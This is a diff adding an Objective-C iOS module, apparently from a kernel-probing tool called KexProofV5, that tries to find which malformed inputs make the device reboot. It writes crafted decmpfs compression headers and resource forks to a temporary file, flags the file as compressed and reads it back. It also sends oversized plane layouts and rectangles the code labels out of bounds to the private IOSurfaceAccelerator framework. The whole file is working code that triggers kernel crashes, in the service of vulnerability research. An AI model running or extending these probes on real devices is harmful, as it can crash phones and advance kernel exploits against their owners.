@@ -1,0 +1,317 @@
+#import "KPRebootIsolationModule.h"
+#import "KPLog.h"
+#import "KPSoftSymbols.h"
+#import <IOSurface/IOSurface.h>
+#import <UIKit/UIKit.h>
+#import <arpa/inet.h>
+#import <dlfcn.h>
+#import <errno.h>
+#import <fcntl.h>
+#import <string.h>
+#import <sys/stat.h>
+#import <sys/xattr.h>
+#import <unistd.h>
+#import <zlib.h>
+
+@interface KPRebootIsolationModule ()
+@property (nonatomic, copy) NSString *identifier;
+@property (nonatomic, copy) NSString *title;
+@property (nonatomic, copy) NSString *subtitle;
+@property (nonatomic, copy) NSString *icon;
+@property (nonatomic, assign) KPTestSection section;
+@end
+
+@implementation KPRebootIsolationModule
+
+- (instancetype)init {
+    self = [super init];
+    if (self) {
+        _identifier = @"v5.reboot.suspects";
+        _title = @"Reboot Suspects (v5.0.122)";
+        _subtitle = @"Isolated breadcrumb steps: decmpfs t4/7/8/11/12 + IOSA x420Lrg/autoTile/posY";
+        _icon = @"exclamationmark.triangle";
+        _section = KPTestSectionKernelProbes;
+    }
+    return self;
+}
+
+- (BOOL)excludedFromRunAll {
+    return YES;
+}
+
+- (NSString *)runReport {
+    NSMutableString *report = [NSMutableString string];
+    [report appendString:@"=== KexProofV5 · Reboot Suspect Isolation (v5.0.122) ===\n"];
+    [report appendFormat:@"iOS %@ uid=%d\n", UIDevice.currentDevice.systemVersion, getuid()];
+
+    // Part 1: Isolated decmpfs type-4/7/8/11/12 sub-probes
+    NSString *dcPath = [NSTemporaryDirectory() stringByAppendingPathComponent:[NSString stringWithFormat:@"kp5_iso_dc_%d.bin", getpid()]];
+    uint8_t rawBlk[4096];
+    for (size_t bi = 0; bi < sizeof(rawBlk); bi++) rawBlk[bi] = (uint8_t)(0x41 + (bi & 0x1f));
+    uLongf cmpLen = compressBound((uLong)sizeof(rawBlk));
+    uint8_t *cmpBuf = (uint8_t *)malloc(cmpLen);
+    if (cmpBuf && compress2(cmpBuf, &cmpLen, rawBlk, sizeof(rawBlk), Z_BEST_COMPRESSION) == Z_OK && cmpLen > 0) {
+        struct { const char *tag; uint32_t decType; uint32_t offLE; BOOL closeBeforeChf; BOOL raw4; uint8_t rawFlag; } rsrcCases[4] = {
+            { "decmpfs:t4off8", 4U, 8U, NO, NO, 0xff },
+            { "decmpfs:t4cls",  4U, 12U, YES, NO, 0xff },
+            { "decmpfs:t8",     8U, 12U, NO, YES, 0x06 },
+            { "decmpfs:t12",    12U, 12U, NO, YES, 0x0f }
+        };
+        for (size_t ci = 0; ci < 4; ci++) {
+            NSString *step = [NSString stringWithUTF8String:rsrcCases[ci].tag];
+            [KPLog.shared setBreadcrumb:step];
+            int fd = open(dcPath.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+            int opErr = -1, rdErr = -1;
+            ssize_t rdRc = -1;
+            uint8_t b0 = 0;
+            if (fd >= 0) {
+                uint64_t claimSz = (uint64_t)sizeof(rawBlk);
+                uint8_t hdr4[16];
+                memcpy(hdr4 + 0, "fpmc", 4);
+                memcpy(hdr4 + 4, &rsrcCases[ci].decType, 4);
+                memcpy(hdr4 + 8, &claimSz, 8);
+                uint32_t chunkLen = rsrcCases[ci].raw4 ? (uint32_t)(1 + sizeof(rawBlk)) : (uint32_t)cmpLen;
+                uint32_t dataRecLen = (uint32_t)(12 + chunkLen);
+                uint32_t dataTotalLen = 4U + dataRecLen;
+                size_t mapOff = 256 + dataTotalLen;
+                size_t rsrcSz = mapOff + 50;
+                uint8_t *rsrc = (uint8_t *)calloc(1, rsrcSz);
+                if (rsrc) {
+                    uint32_t dataOffBE = htonl(256), mapOffBE = htonl((uint32_t)mapOff);
+                    uint32_t dataLenBE = htonl(dataTotalLen), mapLenBE = htonl(50);
+                    memcpy(rsrc + 0, &dataOffBE, 4);
+                    memcpy(rsrc + 4, &mapOffBE, 4);
+                    memcpy(rsrc + 8, &dataLenBE, 4);
+                    memcpy(rsrc + 12, &mapLenBE, 4);
+                    uint32_t recLenBE = htonl(dataRecLen);
+                    memcpy(rsrc + 256, &recLenBE, 4);
+                    uint32_t nBlkLE = 1, offLE = rsrcCases[ci].offLE, lenLE = chunkLen;
+                    memcpy(rsrc + 260, &nBlkLE, 4);
+                    memcpy(rsrc + 264, &offLE, 4);
+                    memcpy(rsrc + 268, &lenLE, 4);
+                    if (rsrcCases[ci].raw4) {
+                        rsrc[272] = rsrcCases[ci].rawFlag;
+                        memcpy(rsrc + 273, rawBlk, sizeof(rawBlk));
+                    } else {
+                        memcpy(rsrc + 272, cmpBuf, chunkLen);
+                    }
+                    uint8_t *rmap = rsrc + mapOff;
+                    memcpy(rmap, rsrc, 16);
+                    uint16_t typeOffBE = htons(28), nameOffBE = htons(50), zero16 = 0;
+                    uint16_t refOffBE = htons(10), resIdBE = htons(1), noNameBE = htons(0xffff);
+                    memcpy(rmap + 24, &typeOffBE, 2);
+                    memcpy(rmap + 26, &nameOffBE, 2);
+                    memcpy(rmap + 28, &zero16, 2);
+                    memcpy(rmap + 30, "cmpf", 4);
+                    memcpy(rmap + 34, &zero16, 2);
+                    memcpy(rmap + 36, &refOffBE, 2);
+                    memcpy(rmap + 38, &resIdBE, 2);
+                    memcpy(rmap + 40, &noNameBE, 2);
+                    int rXa = fsetxattr(fd, "com.apple.decmpfs", hdr4, sizeof(hdr4), 0, 0);
+                    int rRf = fsetxattr(fd, "com.apple.ResourceFork", rsrc, rsrcSz, 0, 0);
+                    if (rsrcCases[ci].closeBeforeChf) {
+                        close(fd);
+                        fd = -1;
+                    }
+                    int rCf = chflags(dcPath.fileSystemRepresentation, 0x00000020U);
+                    if (rXa == 0 && rRf == 0 && rCf == 0) {
+                        errno = 0;
+                        int rfd = open(dcPath.fileSystemRepresentation, O_RDONLY);
+                        opErr = (rfd >= 0) ? 0 : errno;
+                        if (rfd >= 0) {
+                            errno = 0;
+                            rdRc = pread(rfd, &b0, 1, 0);
+                            rdErr = (rdRc >= 0) ? 0 : errno;
+                            close(rfd);
+                        }
+                    }
+                    chflags(dcPath.fileSystemRepresentation, 0);
+                    free(rsrc);
+                }
+                if (fd >= 0) close(fd);
+                unlink(dcPath.fileSystemRepresentation);
+            }
+            NSString *line = [NSString stringWithFormat:@"  %@ -> op=%d rd=%zd(e=%d,b0=0x%02x)", step, opErr, rdRc, rdErr, b0];
+            [KPLog.shared append:line];
+            [report appendFormat:@"%@\n", line];
+        }
+    }
+    if (cmpBuf) free(cmpBuf);
+
+    for (int it = 0; it < 2; it++) {
+        NSString *step = (it == 0) ? @"decmpfs:t7" : @"decmpfs:t11";
+        [KPLog.shared setBreadcrumb:step];
+        int iFd = open(dcPath.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0600);
+        int opErr = -1, rdErr = -1;
+        ssize_t rdRc = -1;
+        uint8_t b0 = 0;
+        if (iFd >= 0) {
+            uint8_t iDec[20] = {
+                'f','p','m','c', (uint8_t)(it == 0 ? 7 : 11),0,0,0, 3,0,0,0, 0,0,0,0,
+                (uint8_t)(it == 0 ? 0x06 : 0x0f), 'K', 'P', '5'
+            };
+            if (fsetxattr(iFd, "com.apple.decmpfs", iDec, sizeof(iDec), 0, 0) == 0) {
+                close(iFd);
+                iFd = -1;
+                chflags(dcPath.fileSystemRepresentation, 0x00000020U);
+                errno = 0;
+                int rI = open(dcPath.fileSystemRepresentation, O_RDONLY);
+                opErr = (rI >= 0) ? 0 : errno;
+                if (rI >= 0) {
+                    errno = 0;
+                    rdRc = pread(rI, &b0, 1, 0);
+                    rdErr = (rdRc >= 0) ? 0 : errno;
+                    close(rI);
+                }
+                chflags(dcPath.fileSystemRepresentation, 0);
+            }
+            if (iFd >= 0) close(iFd);
+            unlink(dcPath.fileSystemRepresentation);
+        }
+        NSString *line = [NSString stringWithFormat:@"  %@ -> op=%d rd=%zd(e=%d,b0=0x%02x)", step, opErr, rdRc, rdErr, b0];
+        [KPLog.shared append:line];
+        [report appendFormat:@"%@\n", line];
+    }
+
+    // Part 2: Isolated IOSurfaceAccelerator v5.0.121 checks (x420Lrg, autoTile[5], posY)
+    void *isaFw = dlopen("/System/Library/PrivateFrameworks/IOSurfaceAccelerator.framework/IOSurfaceAccelerator", RTLD_LAZY);
+    typedef kern_return_t (*KPISACreateFn)(CFAllocatorRef, CFDictionaryRef, CFTypeRef *);
+    typedef kern_return_t (*KPISATransferFn)(CFTypeRef, IOSurfaceRef, IOSurfaceRef, CFDictionaryRef, void *, void *, void *);
+    KPISACreateFn fCreate = isaFw ? (KPISACreateFn)dlsym(isaFw, "IOSurfaceAcceleratorCreate") : NULL;
+    KPISATransferFn fTransfer = isaFw ? (KPISATransferFn)dlsym(isaFw, "IOSurfaceAcceleratorTransferSurface") : NULL;
+    CFTypeRef accel = NULL;
+    if (fCreate) fCreate(kCFAllocatorDefault, NULL, &accel);
+
+    NSDictionary *bgra64Props = @{
+        (__bridge NSString *)kIOSurfaceWidth: @64,
+        (__bridge NSString *)kIOSurfaceHeight: @64,
+        (__bridge NSString *)kIOSurfaceBytesPerElement: @4,
+        (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'BGRA')
+    };
+    IOSurfaceRef liveSurf = IOSurfaceCreate((__bridge CFDictionaryRef)bgra64Props);
+    IOSurfaceRef tileDst = IOSurfaceCreate((__bridge CFDictionaryRef)bgra64Props);
+    if (liveSurf && IOSurfaceLock(liveSurf, 0, NULL) == KERN_SUCCESS) {
+        void *lb = IOSurfaceGetBaseAddress(liveSurf);
+        if (lb) memset(lb, 0x5a, 64 * 64 * 4);
+        IOSurfaceUnlock(liveSurf, 0, NULL);
+    }
+
+    if (accel && fTransfer && liveSurf) {
+        // x420Lrg
+        [KPLog.shared setBreadcrumb:@"iosa:x420Lrg"];
+        kern_return_t x420LrgKr = (kern_return_t)0xe00002c7;
+        uint8_t b0 = 0, b8k = 0, b32k = 0;
+        IOSurfaceRef xLrg = IOSurfaceCreate((__bridge CFDictionaryRef)@{
+            (__bridge NSString *)kIOSurfaceWidth: @64,
+            (__bridge NSString *)kIOSurfaceHeight: @64,
+            (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'x420'),
+            (__bridge NSString *)kIOSurfaceAllocSize: @65536,
+            @"IOSurfacePlaneInfo": @[
+                @{
+                    @"IOSurfacePlaneWidth": @64, @"IOSurfacePlaneHeight": @64,
+                    @"IOSurfacePlaneBytesPerRow": @128, @"IOSurfacePlaneOffset": @0, @"IOSurfacePlaneSize": @8192,
+                    @"IOSurfacePlaneBytesPerCompressedTileHeader": @4,
+                    @"IOSurfacePlaneCompressedTileDataOffset": @32768,
+                    @"IOSurfacePlaneCompressedTileDataSize": @8192,
+                    @"IOSurfacePlaneCompressedTileHeaderSize": @512,
+                    @"IOSurfacePlaneWidthInCompressedTiles": @4,
+                    @"IOSurfacePlaneHeightInCompressedTiles": @4
+                },
+                @{
+                    @"IOSurfacePlaneWidth": @32, @"IOSurfacePlaneHeight": @32,
+                    @"IOSurfacePlaneBytesPerRow": @128, @"IOSurfacePlaneOffset": @8192, @"IOSurfacePlaneSize": @4096
+                }
+            ]
+        });
+        if (xLrg) {
+            if (IOSurfaceLock(xLrg, 0, NULL) == KERN_SUCCESS) {
+                void *xb = IOSurfaceGetBaseAddress(xLrg);
+                if (xb) memset(xb, 0x11, 65536);
+                IOSurfaceUnlock(xLrg, 0, NULL);
+            }
+            @try { x420LrgKr = fTransfer(accel, liveSurf, xLrg, NULL, NULL, NULL, NULL); }
+            @catch (NSException *ex) { (void)ex; x420LrgKr = (kern_return_t)0xe00002bc; }
+            if (IOSurfaceLock(xLrg, kIOSurfaceLockReadOnly, NULL) == KERN_SUCCESS) {
+                const uint8_t *xb = (const uint8_t *)IOSurfaceGetBaseAddress(xLrg);
+                if (xb) { b0 = xb[0]; b8k = xb[8192]; b32k = xb[32768]; }
+                IOSurfaceUnlock(xLrg, kIOSurfaceLockReadOnly, NULL);
+            }
+            CFRelease(xLrg);
+        } else {
+            x420LrgKr = (kern_return_t)0xe00002bd;
+        }
+        NSString *xLine = [NSString stringWithFormat:@"  iosa:x420Lrg -> kr=0x%x(b0=0x%02x,b8k=0x%02x,b32k=0x%02x)",
+                           (unsigned)x420LrgKr, b0, b8k, b32k];
+        [KPLog.shared append:xLine];
+        [report appendFormat:@"%@\n", xLine];
+
+        // autoTile[0..4]
+        const uint32_t autoFmts[5] = { '&420', '&422', 'a420', '&w10', 'x420' };
+        for (size_t afi = 0; afi < 5; afi++) {
+            uint32_t af = autoFmts[afi];
+            NSString *fmtName = [NSString stringWithFormat:@"%c%c%c%c",
+                                 (char)(af >> 24), (char)(af >> 16), (char)(af >> 8), (char)af];
+            [KPLog.shared setBreadcrumb:[NSString stringWithFormat:@"iosa:autoTile:%@", fmtName]];
+            IOSurfaceRef afSurf = IOSurfaceCreate((__bridge CFDictionaryRef)@{
+                (__bridge NSString *)kIOSurfaceWidth: @128,
+                (__bridge NSString *)kIOSurfaceHeight: @128,
+                (__bridge NSString *)kIOSurfacePixelFormat: @(af)
+            });
+            NSString *aLine = nil;
+            if (afSurf) {
+                size_t afSz = IOSurfaceGetAllocSize(afSurf);
+                size_t afPl = IOSurfaceGetPlaneCount(afSurf);
+                if (IOSurfaceLock(afSurf, 0, NULL) == KERN_SUCCESS) {
+                    void *ab = IOSurfaceGetBaseAddress(afSurf);
+                    if (ab && afSz > 0) memset(ab, 0x11, afSz);
+                    IOSurfaceUnlock(afSurf, 0, NULL);
+                }
+                kern_return_t afKr = (kern_return_t)0xe00002c7;
+                @try { afKr = fTransfer(accel, liveSurf, afSurf, NULL, NULL, NULL, NULL); }
+                @catch (NSException *ex) { (void)ex; afKr = (kern_return_t)0xe00002bc; }
+                uint8_t afB0 = 0;
+                if (IOSurfaceLock(afSurf, kIOSurfaceLockReadOnly, NULL) == KERN_SUCCESS) {
+                    const uint8_t *ab = (const uint8_t *)IOSurfaceGetBaseAddress(afSurf);
+                    if (ab && afSz > 0) afB0 = ab[0];
+                    IOSurfaceUnlock(afSurf, kIOSurfaceLockReadOnly, NULL);
+                }
+                aLine = [NSString stringWithFormat:@"  iosa:autoTile:%@ -> sz=%zu pl=%zu kr=0x%x b0=0x%02x",
+                         fmtName, afSz, afPl, (unsigned)afKr, afB0];
+                CFRelease(afSurf);
+            } else {
+                aLine = [NSString stringWithFormat:@"  iosa:autoTile:%@ -> nil", fmtName];
+            }
+            [KPLog.shared append:aLine];
+            [report appendFormat:@"%@\n", aLine];
+        }
+
+        // posY (OOB positive SourceRect/DestRect Y=16 + Height=64 on 64x64 surfaces)
+        if (tileDst) {
+            [KPLog.shared setBreadcrumb:@"iosa:posY"];
+            CFStringRef *srPtr = (CFStringRef *)dlsym(isaFw, "kIOSurfaceAcceleratorSourceRect");
+            CFStringRef *drPtr = (CFStringRef *)dlsym(isaFw, "kIOSurfaceAcceleratorDestRect");
+            NSString *srK = (srPtr && *srPtr) ? (__bridge NSString *)(*srPtr) : @"SourceRect";
+            NSString *drK = (drPtr && *drPtr) ? (__bridge NSString *)(*drPtr) : @"DestRect";
+            NSDictionary *posYOpts = @{
+                srK: @{ @"X": @0, @"Y": @16, @"Width": @64, @"Height": @64 },
+                drK: @{ @"X": @0, @"Y": @16, @"Width": @64, @"Height": @64 }
+            };
+            kern_return_t posYKr = (kern_return_t)0xe00002c7;
+            @try { posYKr = fTransfer(accel, liveSurf, tileDst, (__bridge CFDictionaryRef)posYOpts, NULL, NULL, NULL); }
+            @catch (NSException *ex) { (void)ex; posYKr = (kern_return_t)0xe00002bc; }
+            NSString *pLine = [NSString stringWithFormat:@"  iosa:posY -> kr=0x%x", (unsigned)posYKr];
+            [KPLog.shared append:pLine];
+            [report appendFormat:@"%@\n", pLine];
+        }
+    }
+
+    if (tileDst) CFRelease(tileDst);
+    if (liveSurf) CFRelease(liveSurf);
+    if (accel) CFRelease(accel);
+    [KPLog.shared clearBreadcrumb];
+
+    [report appendString:@"\nVERDICT: REBOOT_SUSPECTS_COMPLETE\n"];
+    return report;
+}
+
+@end
